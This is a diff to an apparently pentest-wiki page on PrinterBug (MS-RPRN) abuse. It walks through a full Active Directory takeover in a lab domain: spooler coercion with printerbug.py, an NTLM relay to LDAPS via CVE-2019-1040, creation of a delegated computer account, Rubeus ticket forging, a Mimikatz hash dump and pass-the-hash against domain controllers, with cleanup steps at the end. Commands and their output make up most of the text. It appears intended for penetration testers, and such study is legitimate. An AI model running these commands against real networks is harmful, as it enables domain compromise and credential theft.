@@ -3,6 +3,7 @@ title : "PrinterBug (MS-RPRN abuse)"
 # pre : ' '
 description : "Triggers RPC call using SpoolService bug."
 date : 2023-05-03T20:08:19+02:00
+lastReviewed: 2026-12-25
 # hidden : true
 # draft : true
 weight : 70
@@ -15,11 +16,13 @@ Triggers RPC call using SpoolService bug.
 
 ## Installation
 
-Make sure you have installed Impacket and download [printerbug.py](https://raw.githubusercontent.com/dirkjanm/krbrelayx/master/printerbug.py).
+Make sure you have installed [Impacket]({{< ref "tools/framework/impacket" >}}) and download [printerbug.py](https://raw.githubusercontent.com/dirkjanm/krbrelayx/master/printerbug.py). Steps 4 to 7 use [Rubeus](https://github.com/GhostPack/Rubeus) and [Mimikatz]({{< ref "tools/framework/mimikatz" >}}) on a Windows system.
 
 ## Step 1 - Is printspooler enabled?
 
-```plain
+CrackMapExec (`cme`) is no longer maintained. The commands in steps 1 and 8 also work with its successor [NetExec]({{< ref "tools/framework/netexec" >}}), replace `cme` with `nxc`.
+
+```shell
 $ cme smb 10.10.20.52 -u crypt0rr -p Welkom1234 -M spooler
 SMB         10.10.20.52     445    DC02             [*] Windows 10.0 Build 17763 x64 (name:DC02) (domain:offsec.nl) (signing:True) (SMBv1:False)
 SMB         10.10.20.52     445    DC02             [+] offsec.nl\crypt0rr:Welkom1234 
@@ -30,7 +33,11 @@ SPOOLER     10.10.20.52     445    DC02             Spooler service enabled
 
 The target (`-t`) should be another Domain Controller than the DC used for triggering.
 
-```plain
+`--remove-mic` abuses [CVE-2019-1040](https://msrc.microsoft.com/update-guide/vulnerability/CVE-2019-1040) to relay from SMB to LDAPS. This only works if the target misses the June 2019 updates, or if NTLMv1 is still allowed. It fails if the target requires [LDAP channel binding](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/ldap-channel-binding).
+
+`--delegate-access` adds a computer account to the domain, and gives it delegation rights on the relayed account. See step 9 to undo this.
+
+```shell
 $ sudo ntlmrelayx.py -t ldaps://dc03.offsec.nl --delegate-access --remove-mic -smb2support --no-validate-privs
 Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation
 
@@ -56,7 +63,7 @@ Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation
 
 Authentication `@10.10.20.52` is the DC checked in step 1. The system at `10.10.20.10` is the IP running `ntlmrelayx.py` from step 2.
 
-```plain
+```shell
 $ python3 printerbug.py 'offsec.nl'/'crypt0rr':'Welkom1234'@10.10.20.52 10.10.20.10
 [*] Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation
 
@@ -80,9 +87,11 @@ If all goes as expected the following will be performed by `ntlmrelayx.py`.
 [*] Adding new computer with username: JDIWKAKA$ and password: pU^Jj391_X6>b result: OK
 ```
 
-A computer account `JDIWKAKA$` with password `pU^Jj391_X6>b` is added to the domain.
+A computer account `JDIWKAKA$` with password `pU^Jj391_X6>b` is added to the domain, with delegation rights on `DC02$`.
 
 ### Step 4 - Calculate RC4 from Password
+
+The password is random. Put it between single quotes if it has characters that are special in PowerShell, such as `$`, `;`, `,`, `(` or `{`.
 
 ```plain
 PS Z:\> .\Rubeus.exe hash /password:pU^Jj391_X6>b
@@ -104,6 +113,8 @@ PS Z:\> .\Rubeus.exe hash /password:pU^Jj391_X6>b
 
 [!] /user:X and /domain:Y need to be supplied to calculate AES and DES hash types!
 ```
+
+Domain Controllers on [Windows Server 2025](https://learn.microsoft.com/en-us/windows-server/get-started/whats-new-windows-server-2025) do not issue RC4 TGTs. For those, add `/user:JDIWKAKA$ /domain:offsec.nl` to also get the AES keys, and use `/aes256` instead of `/rc4` in the next step.
 
 ### Step 5 - Requesting TGT
 
@@ -142,6 +153,8 @@ PS Z:> .\Rubeus.exe asktgt /user:JDIWKAKA$ /domain:offsec.nl /rc4:CC7EC46213E1EB
 ```
 
 ### Step 6 - Impersonate CIFS/LDAP Tickets
+
+The new computer account only has delegation rights on the relayed DC, in this example `DC02$`. Where the examples below show `dc03.offsec.nl`, use the name of that DC, both in `/msdsspn` and in `/dc` of step 7.
 
 #### LDAP
 
@@ -231,7 +244,7 @@ Cached Tickets: (2)
         Kdc Called:
 ```
 
-To validate if the CIFS is working with elevated (remote Administrator privileges) on the target machine, for example use the following `dir \\WIN10-TARGET.offsec.nl\c$`.
+To validate if the CIFS is working with elevated (remote Administrator privileges) on the target machine, for example use the following `dir \\dc02.offsec.nl\c$`.
 
 ### Step 7 - Dump NTLM hash
 
@@ -259,7 +272,7 @@ Credentials:
 
 ### Step 8 - Pass the Hash
 
-```plain
+```shell
 $ cme smb 10.10.20.52-53 -u administrator -H 97f2592347d8fbe42be381726ff9ea83
 SMB         10.10.20.52     445    DC02             [*] Windows 10.0 Build 17763 x64 (name:DC02) (domain:offsec.nl) (signing:True) (SMBv1:False)
 SMB         10.10.20.53     445    DC03             [*] Windows 10.0 Build 20348 x64 (name:DC03) (domain:offsec.nl) (signing:True) (SMBv1:False)
@@ -269,9 +282,9 @@ SMB         10.10.20.53     445    DC03             [+] offsec.nl\administrator:
 
 ### Step 9 - Clean up
 
-`ntlmrelayx.py` added a computer account and gave it delegation rights on the relayed account, in this example `DC02$`. Remove both with Impacket when you are done.
+`ntlmrelayx.py` added a computer account and gave it delegation rights on the relayed account, in this example `DC02$`. Remove both with Impacket when you are done. Add `-use-ldaps` to `rbcd.py` if the Domain Controller enforces LDAP signing.
 
-```plain
+```bash
 rbcd.py -delegate-from 'JDIWKAKA$' -delegate-to 'DC02$' -action remove -dc-ip 10.10.20.53 -hashes :97f2592347d8fbe42be381726ff9ea83 offsec.nl/administrator
 addcomputer.py -computer-name 'JDIWKAKA$' -delete -dc-ip 10.10.20.53 -hashes :97f2592347d8fbe42be381726ff9ea83 offsec.nl/administrator
 ```
